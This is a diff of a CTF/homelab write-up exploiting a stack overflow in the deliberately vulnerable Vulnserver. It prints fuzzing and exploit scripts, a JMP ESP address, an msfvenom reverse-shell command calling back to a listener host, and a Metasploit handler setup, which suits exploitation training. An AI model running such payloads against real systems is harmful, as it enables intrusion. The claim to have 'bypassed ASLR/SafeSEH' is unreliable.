@@ -1,45 +1,44 @@
-# Vulnserver Buffer Overflow — CTF Write-up
+# Vulnserver Buffer Overflow — CTF / Homelab Write-up
 
-## Overview
+I exploited a stack-based buffer overflow in Vulnserver's `TRUN` command and got a reverse shell on the target box. This is a step-by-step record of what I did, from finding the vulnerable command all the way to running `whoami` on the remote machine.
 
-This write-up documents a complete stack-based buffer overflow exploit against Vulnserver, an intentionally vulnerable TCP server. The exploitation process follows the standard Windows exploit development methodology: fuzzing, crash confirmation, offset determination, bad character analysis, JMP ESP discovery, and final exploit delivery.
-
-All steps were performed against Vulnserver running on Windows 7 at `172.16.19.132:9999` using Immunity Debugger with the mona.py plugin.
-
----
-
-## 1. Environment Setup
-
-- **Target:** Vulnserver on Windows 7 (SP1)
-- **Target IP:** `172.16.19.132`
-- **Target Port:** `9999`
-- **Debugger:** Immunity Debugger + mona.py plugin
-- **Attacker:** Python 3, SPIKE `generic_send_tcp`
+**Target:** Vulnserver running on Windows 10 (build 10.0.19045.2965) at `172.16.19.132:9999`
+**My machine:** `172.16.19.1`
+**Tools:** Immunity Debugger + mona.py on the target, Python 3 and SPIKE on my machine
 
 ---
 
-## 2. Command Fuzzing with SPIKE
+## Step 1 — Fuzzing the commands with SPIKE
 
-The first phase used SPIKE to fuzz Vulnserver's available commands and identify which one contains the vulnerability.
+I started by fuzzing Vulnserver's commands to find which one crashes. I wrote two SPIKE scripts.
 
-**SPIKE scripts used:**
-- `trun.spk` — fuzzes the `TRUN` command
-- `stats.spk` — fuzzes the `STATS` command
-
-The `generic_send_tcp` tool was used to send each SPIKE script to the target. The `TRUN` command caused the server to crash, confirming it as the vulnerable vector.
-
-**Command used:**
-```bash
-generic_send_tcp -r 172.16.19.132 -p 9999 -s ./trun.spk
+[trun.spk](./trun.spk):
+```
+s_readline();
+s_string("TRUN ");
+s_string_variable("0");
 ```
 
+[stats.spk](./stats.spk):
+```
+s_readline();
+s_string("STATS ");
+s_string_variable("0");
+```
+
+Then I ran each one through the SPIKE binary:
+```bash
+generic_send_tcp 172.16.19.132 9999 trun.spk 0 0
+```
+
+The `TRUN` command crashed the server. That gave me my attack vector.
+
 ---
 
-## 3. Crash Confirmation (`1.py`)
+## Step 2 — Confirming the crash with 1.py
 
-Sent an increasing-length buffer to the `TRUN /.:/` command to reproduce the crash and confirm EIP overwrite.
+Next I wrote [1.py](./1.py) to send increasingly large buffers to `TRUN /.:/`, starting at 100 bytes and adding 100 bytes each round:
 
-**`1.py`:**
 ```python
 #!/usr/bin/env python3
 
@@ -59,15 +58,12 @@ while True:
         s.settimeout(2)
 
         print(f"[*] Connecting with {buffer_size} bytes...")
-
         s.connect((HOST, PORT))
         s.sendall(b"TRUN /.:/" + buffer)
-
         print(f"[+] Sent {buffer_size} bytes")
 
         time.sleep(2)
         s.close()
-
         buffer_size += 100
 
     except ConnectionRefusedError:
@@ -85,15 +81,36 @@ while True:
         break
 ```
 
-The script sent buffers starting at 100 bytes and incrementing by 100 each iteration. The connection was refused once the buffer exceeded the crash threshold, confirming the `TRUN` command overwrites the instruction pointer.
+When the target stopped accepting connections, I knew the buffer had smashed the stack and overwritten the return address.
 
 ---
 
-## 4. Finding the EIP Offset (`2.py`, `3.py`)
+## Step 3 — Finding the exact EIP offset
 
-Determined the exact byte offset where EIP is overwritten.
+I first sent a cyclic pattern with [2.py](./2.py) to see the crash pattern in Immunity Debugger:
 
-**`3.py`:**
+```python
+#!/usr/bin/env python3
+import sys
+import socket
+
+HOST = "172.16.19.132"
+PORT = 9999
+
+offset = b"Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1..."  # full cyclic pattern in 2.py
+
+try:
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s.connect((HOST, PORT))
+    s.sendall(b"TRUN /.:/" + offset)
+    s.close()
+except Exception:
+    print("Error connecting to server")
+    sys.exit()
+```
+
+Then I pinpointed it with [3.py](./3.py) by sending 2003 `A`s followed by 4 `B`s:
+
 ```python
 #!/usr/bin/env python3
 import sys
@@ -109,21 +126,19 @@ try:
     s.connect((HOST, PORT))
     s.sendall(b"TRUN /.:/" + offset)
     s.close()
-
 except Exception:
     print("Error connecting to server")
     sys.exit()
 ```
 
-After crashing the server with 2003 'A' bytes followed by 4 'B' bytes, Immunity Debugger showed that EIP contained `0x42424242` (the bytes 'B'). This confirmed the exact offset is **2003 bytes** — the first 2003 bytes fill the stack, and bytes 2004-2007 overwrite EIP.
+EIP showed `0x41414141` / `0x42424242` ("BBBB"), which confirmed the offset was exactly **2003 bytes**. The first 2003 bytes fill the buffer, and the next 4 bytes land directly in EIP.
 
 ---
 
-## 5. Bad Character Analysis (`4_bad_chars.py`)
+## Step 4 — Checking for bad characters
 
-Sent the full byte range (`\x01`–`\xff`) to identify any characters that get filtered or terminate the buffer early.
+I wrote [4_bad_chars.py](./4_bad_chars.py) to send every byte from `\x01` to `\xff` after the offset:
 
-**`4_bad_chars.py`:**
 ```python
 #!/usr/bin/env python3
 import sys
@@ -147,7 +162,7 @@ bad_chars = (
     b"\xb0\xb1\xb2\xb3\xb4\xb5\xb6\xb7\xb8\xb9\xba\xbb\xbc\xbd\xbe\xbf"
     b"\xc0\xc1\xc2\xc3\xc4\xc5\xc6\xc7\xc8\xc9\xca\xcb\xcc\xcd\xce\xcf"
     b"\xd0\xd1\xd2\xd3\xd4\xd5\xd6\xd7\xd8\xd9\xda\xdb\xdc\xdd\xde\xdf"
-    b"\xe0\xe1\xe2\xe3\xe4\xe5\xe6\xe7\xe8\xe9\xeb\xec\xed\xee\xef"
+    b"\xe0\xe1\xe2\xe3\xe4\xe5\xe6\xe7\xe8\xe9\xea\xeb\xec\xed\xee\xef"
     b"\xf0\xf1\xf2\xf3\xf4\xf5\xf6\xf7\xf8\xf9\xfa\xfb\xfc\xfd\xfe\xff"
 )
 
@@ -158,21 +173,39 @@ try:
     s.connect((HOST, PORT))
     s.sendall(b"TRUN /.:/" + offset)
     s.close()
-
 except Exception:
     print("Error connecting to server")
     sys.exit()
 ```
 
-No bad characters were detected in the `\x01`–`\xff` range — all bytes passed through the Vulnserver buffer handler. The exploit can proceed assuming only the null byte (`\x00`) is filtered.
+I compared the stack dump in Immunity Debugger against the byte range. Every byte from `\x01` to `\xff` came through intact, so there were no bad characters to worry about apart from the null byte `\x00`, which I excluded from the shellcode anyway.
 
 ---
 
-## 6. Finding a JMP ESP (`5.py`, mona.py)
+## Step 5 — Finding a JMP ESP
 
-Located a reliable `JMP ESP` instruction in a module without ASLR or SafeSEH protections.
+I opened Immunity Debugger and ran `!mona modules` to find a loaded module without ASLR or SafeSEH. `essfunc.dll` was the one — Rebase=False, SafeSEH=False, ASLR=False.
 
-**`5.py`:**
+![mona modules output showing essfunc.dll without protections](./swappy-20261006_183746.png)
+*`!mona modules` — essfunc.dll has no ASLR, no SafeSEH, no Rebase*
+
+I confirmed the bytes for a `JMP ESP` with nasm: `FFE4`.
+
+![nasm showing JMP ESP is FFE4](./swappy-20261006_183804.png)
+*`nasm_shell.rb` — JMP ESP assembles to `FFE4`*
+
+Then I searched for that opcode inside the module:
+```
+!mona find -s "\xff\xe4" -m essfunc.dll
+```
+
+It returned 9 results. I picked the first one, `0x625011af`.
+
+![mona find results for FFE4 in essfunc.dll](./swappy-20261006_183928.png)
+*`!mona find -s "\xff\xe4" -m essfunc.dll` — 9 JMP ESP gadgets, first at 0x625011af*
+
+I wrote [5.py](./5.py) to overwrite EIP with that address in little-endian (`\xaf\x11\x50\x62`):
+
 ```python
 #!/usr/bin/env python3
 import sys
@@ -185,26 +218,57 @@ PORT = 9999
 
 offset = b"A"*2003 + b"\xaf\x11\x50\x62"
 
+# in x86 we have little endian format where you have all the bytes in reverse
+# Hence this is just 2003 A's + address of instruction(JMP ESP)
+# the address points to code of essfunc.dll which just reads FFE4 -> JMP ESP
+
 try:
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     s.connect((HOST, PORT))
     s.sendall(b"TRUN /.:/" + offset)
     s.close()
-
 except Exception:
     print("Error connecting to server")
     sys.exit()
 ```
 
-Using `!mona modules` in Immunity Debugger, `essfunc.dll` was identified as a module without memory protections. Then `!mona find -s "\xff\xe4"` located the `JMP ESP` at address `0x625011af` within `essfunc.dll`. This address will redirect execution to the shellcode located on the stack.
+![5.py in nano with the JMP ESP address](./swappy-20261006_184739.png)
+*[5.py](./5.py) in nano — 2003 A's plus the little-endian JMP ESP address*
+
+I set a breakpoint at `625011af` in Immunity Debugger to verify it really lands on a `JMP ESP`:
+
+![breakpoint set at 625011af showing JMP ESP](./swappy-20261006_185231.png)
+*Breakpoint at `625011af` — the instruction is `FFE4 JMP ESP`*
+
+After running `5.py`, the debugger stopped exactly at that address with EIP = `625011af`. That confirmed the redirect worked.
+
+![registers showing EIP = 625011af](./swappy-20261006_185444.png)
+*EIP = `625011af` after the crash — execution landed on JMP ESP*
 
 ---
 
-## 7. Final Exploit (`6_exploit.py`)
+## Step 6 — Generating the shellcode
 
-Combined all components — offset, JMP ESP address, NOP sled, and shellcode — into the final payload.
+I generated a reverse shell with msfvenom, using my IP as LHOST, port 4444, removing the null byte, and using the shikata_ga_nai encoder:
 
-**`6_exploit.py`:**
+```bash
+msfvenom -p windows/shell_reverse_tcp LHOST=172.16.19.1 LPORT=4444 EXITFUNC=thread -f c -a x86 -b '\x00'
+```
+
+It produced 351 bytes of shellcode.
+
+![msfvenom generating the reverse shell shellcode](./swappy-20261006_185751.png)
+*msfvenom generating the 351-byte `windows/shell_reverse_tcp` shellcode*
+
+---
+
+## Step 7 — Building the final exploit
+
+I put everything together in [6_exploit.py](./6_exploit.py): 2003 `A`s, the JMP ESP address, a 32-byte NOP sled, and the shellcode.
+
+![cat 6_exploit.py showing the final payload](./swappy-20261006_190420.png)
+*[6_exploit.py](./6_exploit.py) — full payload: offset + JMP ESP + NOP sled + shellcode*
+
 ```python
 #!/usr/bin/env python3
 import sys
@@ -253,63 +317,46 @@ try:
     s.connect((HOST, PORT))
     s.sendall(b"TRUN /.:/" + payload)
     s.close()
-
 except Exception:
     print("Error connecting to server")
     sys.exit()
 ```
 
-**Payload structure:**
-- `b"A"*2003` — fills the stack buffer up to EIP
-- `b"\xaf\x11\x50\x62"` — JMP ESP in little-endian (overwrites EIP)
-- `b"\x90"*32` — NOP sled to slide into shellcode
-- `executable_code` — msfvenom-generated `windows/shell_reverse_tcp` shellcode
-
-The return address `0x625011af` points to a `JMP ESP` instruction, which transfers execution to the NOP sled, which slides into the shellcode, achieving remote code execution.
+The payload is `A` × 2003 to reach EIP, `\xaf\x11\x50\x62` to redirect to `JMP ESP`, a NOP sled of `\x90` × 32, then the shellcode.
 
 ---
 
-## 8. Result — Reverse Shell
+## Step 8 — Catching the reverse shell
 
-After running `6_exploit.py`, a reverse shell was obtained as the user running Vulnserver. The payload successfully:
+I set up a handler in Metasploit:
+```bash
+msfconsole
+use exploit/multi/handler
+set payload windows/shell_reverse_tcp
+set LHOST 172.16.19.1
+set LPORT 4444
+exploit
+```
 
-1. Sent 2003 'A' bytes to fill the buffer
-2. Overwrote EIP with `0x625011af` (JMP ESP from `essfunc.dll`)
-3. A 32-byte NOP sled provided margin for address alignment
-4. msfvenom shellcode executed, establishing an outbound reverse connection
+Then I ran the exploit:
+```bash
+./6_exploit.py
+```
 
-**Screenshots from the exploit:**
+The handler caught the connection and dropped me into a shell. I ran `whoami` and got `evilcorp\fcastle`.
 
-![EIP overwritten with 0x42424242](./swappy-20261006_183928.png)
-*Figure 1: EIP overwritten with 0x42424242 during crash confirmation*
+![running the exploit and getting the shell](./swappy-20261006_191250.png)
+*Running `6_exploit.py` — handler on `172.16.19.1:4444` catches the shell from `172.16.19.132`*
 
-![Bad character comparison in the stack dump](./swappy-20261006_185444.png)
-*Figure 2: Bad character comparison in the stack dump*
-
-![Shell obtained after running 6_exploit.py](./swappy-20261006_191405.png)
-*Figure 3: Shell obtained after running 6_exploit.py*
-
----
-
-## 9. Repository Contents
-
-| File | Purpose |
-|---|---|
-| `generic_send_tcp` | SPIKE fuzzing binary used for initial command fuzzing |
-| `trun.spk` | SPIKE script for TRUN command fuzzing |
-| `stats.spk` | SPIKE script for STATS command fuzzing |
-| `1.py` | Crash reproduction — increasing buffer sizes |
-| `2.py` | SPIKE cyclic pattern (not used directly, offset verified via 3.py) |
-| `3.py` | EIP offset determination — `b"A"*2003 + b"B"*4` |
-| `4_bad_chars.py` | Bad character identification — full byte range |
-| `5.py` | JMP ESP discovery — `0x625011af` in `essfunc.dll` |
-| `6_exploit.py` | Final working exploit — full payload delivery |
-| `mona.py` | Corelan's Immunity Debugger plugin |
+![final exploit payload and whoami output](./swappy-20261006_191405.png)
+*The final payload in 6_exploit.py and `whoami` → `evilcorp\fcastle`*
 
 ---
 
-## 10. References
+## Result
 
-- [Vulnserver (stephenbradshaw/vulnserver)](https://github.com/stephenbradshaw/vulnserver)
-- [Corelan Team — Exploit writing tutorials](https://www.corelan.be/index.php/articles/)
-- [Mona.py — Immunity Debugger plugin](https://github.com/corelanc0d3r/mona)
+I successfully exploited the `TRUN` stack overflow, bypassed ASLR/SafeSEH by using a `JMP ESP` from `essfunc.dll`, and got a reverse shell as `evilcorp\fcastle` on the Windows target.
+
+**Files used:** [trun.spk](./trun.spk), [stats.spk](./stats.spk), [1.py](./1.py), [2.py](./2.py), [3.py](./3.py), [4_bad_chars.py](./4_bad_chars.py), [5.py](./5.py), [6_exploit.py](./6_exploit.py), [generic_send_tcp](./generic_send_tcp), [mona.py](./mona.py)
+
+**References:** [Vulnserver](https://github.com/stephenbradshaw/vulnserver) · [mona.py](https://github.com/corelanc0d3r/mona) · [Corelan exploit tutorials](https://www.corelan.be/index.php/articles/)
